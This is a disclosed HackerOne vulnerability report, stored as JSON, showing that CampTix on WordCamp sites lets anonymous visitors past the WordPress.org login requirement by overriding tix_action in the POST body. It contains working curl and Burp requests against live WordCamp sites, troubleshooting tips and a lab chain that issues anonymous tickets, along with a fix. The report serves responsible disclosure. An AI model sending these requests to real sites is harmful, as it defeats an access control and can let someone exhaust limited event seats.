@@ -1,0 +1,131 @@
+{
+  "id": 4118800,
+  "global_id": "Z2lkOi8vaGFja2Vyb25lL1JlcG9ydC80MTE4ODAw",
+  "url": "https://hackerone.com/reports/4118800",
+  "title": "CampTix \"require login\" bypass on WordCamp sites: anonymous visitors can complete ticket checkout by overriding `tix_action` in the POST body",
+  "state": "Closed",
+  "substate": "resolved",
+  "severity_rating": "medium",
+  "readable_substate": "Resolved",
+  "created_at": "2026-10-16T06:11:15.404Z",
+  "submitted_at": "2026-10-16T06:11:15.725Z",
+  "is_member_of_team?": false,
+  "is_organization_group_member?": false,
+  "is_triager?": false,
+  "reporter": {
+    "disabled": false,
+    "username": "hackwithrijul",
+    "url": "/hackwithrijul",
+    "profile_picture_urls": {
+      "small": "https://profile-photos.hackerone-user-content.com/variants/9jvgg5qwt1kfavoavh3r0c8q6lkx/324c26e3e97dbf1b7fba89a867e5c1f98baf7f31597ec50d1667c465821fad8c"
+    },
+    "is_me?": false,
+    "cleared": false,
+    "verified": true,
+    "hackerone_triager": false,
+    "hacker_mediation": false
+  },
+  "team": {
+    "id": 55,
+    "url": "https://hackerone.com/wordpress",
+    "handle": "wordpress",
+    "profile_picture_urls": {
+      "small": "https://profile-photos.hackerone-user-content.com/variants/000/000/055/f114d1d31f904e3b903cd99a6cf566bb531f8401_original.jpg/0310d38ec7d2e5369a68b98d485ef968a8332e5fbe896c6e25a8bb74657aa775",
+      "medium": "https://profile-photos.hackerone-user-content.com/variants/000/000/055/f114d1d31f904e3b903cd99a6cf566bb531f8401_original.jpg/0cd97045e55d2b67a8df94e34b1febbbb747582d2a2c7d9b44406a266e7c198b"
+    },
+    "permissions": [],
+    "submission_state": "open",
+    "default_currency": "usd",
+    "awards_miles": false,
+    "offers_bounties": true,
+    "state": "public_mode",
+    "only_cleared_hackers": false,
+    "pentest_feature_enabled?": false,
+    "pentest_retesting_ends_at": null,
+    "profile": {
+      "name": "WordPress",
+      "twitter_handle": "wordpress",
+      "website": "https://wordpress.org/",
+      "about": "Beautiful sites of any kind."
+    }
+  },
+  "has_bounty?": true,
+  "can_view_team": true,
+  "can_view_report": true,
+  "is_external_bug": false,
+  "is_published": false,
+  "is_participant": false,
+  "has_collaborators": true,
+  "submitted_by_team_member": false,
+  "submitted_with_assistant": true,
+  "stage": 4,
+  "public": true,
+  "visibility": "full",
+  "cve_ids": [],
+  "singular_disclosure_disabled": false,
+  "disclosed_at": "2026-12-10T14:36:53.474Z",
+  "bug_reporter_agreed_on_going_public_at": "2026-11-10T14:36:45.919Z",
+  "team_member_agreed_on_going_public_at": null,
+  "comments_closed?": false,
+  "facebook_team?": false,
+  "team_private?": false,
+  "vulnerability_information": "## Summary\n\nEvery WordCamp site requires visitors to log in with a WordPress.org account before getting a ticket (`plugins/camptix/addons/require-login.php`). The gate decides what to block by reading `$_REQUEST['tix_action']`, but CampTix decides what to *run* by reading `$_GET['tix_action']`. PHP builds `$_REQUEST` with POST overriding GET, so an anonymous request with `?tix_action=checkout` in the URL and `tix_action=payment_notify&tix_payment_token=x` in the body is waved through by the gate (it looks like a payment webhook) while CampTix executes the checkout step. Result: tickets are issued to anonymous visitors, with no WordPress.org account attached.\n\n## Root cause\n\n`public_html/wp-content/plugins/camptix/addons/require-login.php` (`block_unauthenticated_actions()`, hooked on `template_redirect` priority 7, before CampTix):\n```php\nif ( 'payment_notify' === $_REQUEST['tix_action'] && isset( $_REQUEST['tix_payment_token'] ) ) {\n    return;   // \"Bypass for payment webhook notifications.\"\n}\nif ( 'attendee_info' === $_REQUEST['tix_action'] && isset( $_REQUEST['tix_coupon'], $_REQUEST['tix_coupon_submit'] ) ) {\n    return;   // \"Bypass for coupon validation\"\n}\nif ( ! is_user_logged_in() ) { … redirect to login … }\n```\n`public_html/wp-content/plugins/camptix/camptix.php` (`template_redirect()`, ~line 4423):\n```php\n$tix_action = sanitize_text_field( wp_unslash( $_GET['tix_action'] ?? '' ) );\n…\n} elseif ( 'checkout' == $tix_action ) {\n    $this->shortcode_contents = $this->form_checkout();\n```\nThe payment gateways also key on `$_GET['tix_action'] === 'payment_notify'` (e.g. `addons/payment-paypal.php:250`), so the body value triggers nothing else. The gate and the dispatcher read the same parameter from different sources.\n\n## Steps to reproduce\n\n### A. Live, non-mutating confirmation (no ticket created)\nLogged out, against any WordCamp tickets page (tested 2026-10-16 on `manchester.wordcamp.org/2026/tickets/` and `delhi.wordcamp.org/2026/tickets/`):\n```bash\n# 1. Normal request: the gate sends the visitor to log in\ncurl -s -o /dev/null -w \"%{http_code} %{redirect_url}\\n\" \\\n  'https://manchester.wordcamp.org/2026/tickets/?tix_action=attendee_info'\n# 302 https://login.wordpress.org/?from=manchester.wordcamp.org&redirect_to=…\n\n# 2. Same URL, gate overridden from the body: the attendee-information step renders\ncurl -s -o page.html -w \"%{http_code}\\n\" --data 'tix_action=payment_notify&tix_payment_token=x' \\\n  'https://manchester.wordcamp.org/2026/tickets/?tix_action=attendee_info'\n# 200, page contains id=\"tix\" and the tix-attendee-form\n```\nObserved:\n\n| Request (logged out) | Manchester 2026 | Delhi 2026 |\n|---|---|---|\n| `GET ?tix_action=attendee_info` | 302 → login.wordpress.org | 302 → login.wordpress.org |\n| same + body `tix_action=payment_notify&tix_payment_token=x` | 200, attendee form | 200, attendee form |\n\nI stopped here on live sites so no fake attendee was created at a real event.\n\n#### Burp Suite Repeater (re-captured 2026-10-16 05:42 UTC, logged out, no cookies)\n\nPaste each request into Repeater, set the target to `https://manchester.wordcamp.org:443`, and turn on \"Update Content-Length\".\n\n**Request 1 (control): blocked by the gate**\n```http\nGET /2026/tickets/?tix_action=attendee_info HTTP/1.1\nHost: manchester.wordcamp.org\nUser-Agent: Mozilla/5.0 (Macintosh) BugBountyResearch/1.0\nAccept: */*\nConnection: close\n\n```\n**Response 1**\n```http\nHTTP/1.1 302 Found\nServer: nginx\nContent-Type: text/html; charset=UTF-8\nVary: accept, content-type, accept-encoding, cookie\nX-Redirect-By: WordPress\nLocation: https://login.wordpress.org/?from=manchester.wordcamp.org&redirect_to=https%3A%2F%2Fmanchester.wordcamp.org%2F2026%2Ftickets%2F%3Ftix_action%3Dattendee_info&locale=en_US&wcname=WordCamp+Manchester+2026\n```\n\n**Request 2 (bypass): same URL, `tix_action` overridden in the POST body**\n```http\nPOST /2026/tickets/?tix_action=attendee_info HTTP/1.1\nHost: manchester.wordcamp.org\nUser-Agent: Mozilla/5.0 (Macintosh) BugBountyResearch/1.0\nAccept: */*\nContent-Type: application/x-www-form-urlencoded\nContent-Length: 45\nConnection: close\n\ntix_action=payment_notify&tix_payment_token=x\n```\n**Response 2 (abridged)**\n```http\nHTTP/1.1 200 OK\nServer: nginx\nContent-Type: text/html; charset=UTF-8\nVary: accept, content-type, accept-encoding, cookie\nLink: <https://manchester.wordcamp.org/2026/wp-json/wp/v2/pages/13>; rel=\"alternate\"; title=\"JSON\"; type=\"application/json\"\n\n…\n<div id=\"tix\" class=\"tix-has-dynamic-receipts\">\n  <div id=\"tix-notices\">…Before purchasing your tickets, please log in with your WordPress.org account…</div>\n  <form id=\"tix_checkout_form\" action=\"/2026/tickets/?tix_action=checkout#tix\" method=\"POST\">\n    <h2>Order Summary</h2> … <strong>£0.00</strong> …\n    <h2 id=\"tix-registration-information\">Registration Information</h2>\n    …attendee fields…\n```\nThe control gets a `302` redirect to the WordPress.org login. The bypass gets a `200` with the checkout/attendee form (`tix_checkout_form`), which posts to `?tix_action=checkout`. The login notice is still shown, but the gate no longer blocks the step. Raw files: `evidence/W1_burp_request_{control,bypass}.txt`, `evidence/W1_bypass_hdr.txt`, `evidence/W1_bypass_body.html`.\n\n**If Burp shows a 302 for Request 2, check these:**\n- `Content-Type: application/x-www-form-urlencoded` must be present. Without it, PHP does not parse the body, `$_REQUEST['tix_action']` stays `attendee_info`, and the gate redirects. Burp's manual \"change method\" can leave it out.\n- The method must be `POST`. A GET with a body is ignored.\n- The body must be exactly `tix_action=payment_notify&tix_payment_token=x`, with no trailing newline counted in a stale `Content-Length` (enable \"Update Content-Length\").\n- The path must keep the trailing slash: `/2026/tickets/`. Without it you get a 301.\n- Don't follow redirects in Repeater. The 302 you see may be Request 1, which is expected.\n\n### B. Full chain in a local lab (WordCamp code, CampTix + require-login addon)\n1. Logged out, `POST /tickets/?tix_action=checkout` with body:\n   ```\n   tix_action=payment_notify&tix_payment_token=x\n   &tix_tickets_selected[<ticket_id>]=1\n   &tix_attendee_info[1][first_name]=Test&tix_attendee_info[1][last_name]=Anon&tix_attendee_info[1][email]=anon@example.test\n   &tix_payment_method=none (free ticket)\n   ```\n2. Response: `302` to the `access_tickets` page; a `tix_attendee` post is **published** with an empty `tix_username`.\n3. Control: the same request without the body override → `302` to `wp-login.php`, nothing created.\nReproduced three times, with both bypass values (`payment_notify` + token, and `attendee_info` + empty `tix_coupon` + `tix_coupon_submit`).\n\n\n\n## Remediation\n\nIn `block_unauthenticated_actions()`, read the action from the same place CampTix does (`$_GET['tix_action']`), and match webhook bypasses strictly to the request shape the gateways expect (GET action + the gateway's own verification), e.g.:\n```php\n$action = sanitize_text_field( wp_unslash( $_GET['tix_action'] ?? '' ) );\n```\nApply the same fix to `user_is_editing_ticket()` / `get_sanitized_tix_parameters()` if they read `$_REQUEST`.\n\n## Attachments\n- Live response comparison (above), lab notes `agents/wordcamp.md`.\n\n## Impact\n\n## Impact\n\n- The WordPress.org login requirement on WordCamp ticketing is a deliberate control: tickets are tied to a wordpress.org identity for code-of-conduct enforcement, attendee badges/profile links, and per-account rules. Anonymous checkout produces attendees with no account attached, so those rules never apply.\n- An unauthenticated attacker can script registrations for free tickets (many WordCamps and Campus Connect events are free or low cost), exhausting limited seats under throwaway names and emails. Only the per-IP throttle in camptix-tweaks limits this.\n- No data exposure.",
+  "weakness": {
+    "id": 27,
+    "name": "Improper Authentication - Generic"
+  },
+  "original_report_id": null,
+  "original_report_url": null,
+  "attachments": [
+    {
+      "id": 7002965,
+      "file_name": "recording-1792130840330.webm",
+      "expiring_url": "https://hackerone-us-west-2-production-attachments.s3.us-west-2.amazonaws.com/y7ixthtnnk06l8336eewjebf47pl?response-content-disposition=attachment%3B%20filename%3D%22recording-1792130840330.webm%22%3B%20filename%2A%3DUTF-8%27%27recording-1792130840330.webm&response-content-type=video%2Fwebm&X-Amz-Algorithm=AWS4-HMAC-SHA256&X-Amz-Credential=ASIAQGK6FURQQTE4EB65%2F20261210%2Fus-west-2%2Fs3%2Faws4_request&X-Amz-Date=20261210T214758Z&X-Amz-Expires=3600&X-Amz-Security-Token=IQoJb3JpZ2luX2VjEE0aCXVzLXdlc3QtMiJGMEQCIEHvV7v2ofmbUM4UEQzVh1sa4qq6J6Ye0cIxQOBu7zgxAiA2ituhHH%2BZBPQ8B%2Bsh9PVk605I4jv2LAxex%2BhGgW3WLiqxBQgWEAMaDDAxMzYxOTI3NDg0OSIMQtiamRF%2F0pKTreTQKo4FioxeqjrrnrMhraCHHIrzmYg6crb%2FBO632X0JBIMr1814f37OXCPs%2FeIhVUQ2nTEzqtiiarXOqNRp45jgN4xBYDVTw1G79JrrEWA7kf4eCH9z0kzFeqn73IvepclgKNdrLDydt1q%2Fb60gMUCeXoTBsaQcVInZaJo30vU8QywCFiiqCy1%2FY08Bux7TArY1af1fFBt3Z5IdvJfBXxh%2Bu4FqJDSF4rnQ2eokbvCRvksG6bMetRPq8aDcrBHjqI02CVX%2BqWp5QY%2FL6ZCh6bFWYLcNLcFj9fwn9XEhDU9qSYBMgEnI1YKJxoCejjFuTqg%2BTanIexG0ifFrqq4GWGJUOZDDA10L7Yt55pgaBNCcOjg2BBSNwFt%2BNmu2pFLQVv%2FC6kib08sjursMicRCDAZRkCxEavKMFCEUrkMV3O16bSJlh9N3q%2FiCa9TJ2aswC2%2FX8CAuumlr8ROHmMPd3hjwI39%2B%2B9Ng0DN3xqTI4AWCrUH%2FL8ZZ%2FKjvN%2BPxxwvGhbgEu%2Fl%2BmCZF7ODiXJESc9ETzEP3%2BkTE1XjeVPr7tvxU8ch5EdGswtsa5NyKM78hgsSXLifVfsqn1mYXMcGui%2FUnmsShExTj%2BAqWiS7dEYT6VdKhd82brNZaxBvUeBXZ6vX%2FtbhPVFscfpfR4iKr3dWrbditvh2unB2sqi%2BUuxApd604%2FtpnQQhyeznkB%2BW2ynsWJ8S3Pgs30ojGRYRleHKnG%2B%2BuuQPwWDHHJKYv%2FDfPlw6qDSUzLUQCtTvMZHliFDz7Y%2BzDiF3oCUvFNiasX%2FAM8Sojohjt9Y9v3I94pKXLJubAoJd6434Umvza8BH1r1P8D%2BxgqxU2neiMcLihcbtBfDyO3oHOfXHWLV6C0pCvb6jyMJuY7NgGOrIBdovLLgK7T9ehuXCfiUMiwbra79aQGc469lj0dppx9IfKtSSGMe78X%2Ff%2Fyb%2F%2BL%2BehT%2BQBpgpLpevXAqW5KRSOe5YY2mvM3u7ygz1%2BRJ1%2FsQ0NLpb%2FWrINEqLKAhxZ3A7FZHZ2Q99996Vg%2FY1kGvoEV3GB%2FX8o9oHi0%2BZ0miUPLQ6gBRmBgQ2E8f3X4wVc0yFPgSqPclGIFEWdP2wp9K7jaCMeFmg7UKUXBcWetXfi8j8B%2FA%3D%3D&X-Amz-SignedHeaders=host&X-Amz-Signature=5eb15949f8d46b3118a7a3cf3ea528c59be5be7ec5f65f5dcba9dd2e3345d316",
+      "file_size": 5093056,
+      "type": "video/webm",
+      "moderated": null
+    }
+  ],
+  "allow_singular_disclosure_at": "2026-12-10T14:36:46.130Z",
+  "allow_singular_disclosure_after": -25872.641247949,
+  "singular_disclosure_allowed": true,
+  "vote_count": 7,
+  "voters": [
+    "zy9ard3",
+    "2026",
+    "hackwithrijul",
+    "p1nnamb0",
+    "jayavardhan_",
+    "affan151",
+    "littlegoat0909"
+  ],
+  "severity": {
+    "rating": "medium",
+    "author_type": "User"
+  },
+  "structured_scope": {
+    "databaseId": 2756,
+    "asset_type": "WILDCARD",
+    "asset_identifier": "*.wordcamp.org",
+    "max_severity": "critical"
+  },
+  "abilities": {
+    "assignable_team_members": [],
+    "assignable_team_member_groups": [],
+    "can_view_ave_report?": false
+  },
+  "is_exploit_agent_supported?": false,
+  "is_linear_agent_ui_supported?": false,
+  "summaries": [
+    {
+      "category": "team",
+      "can_view?": true,
+      "can_create?": false
+    },
+    {
+      "category": "researcher",
+      "can_view?": true,
+      "can_create?": false
+    }
+  ]
+}
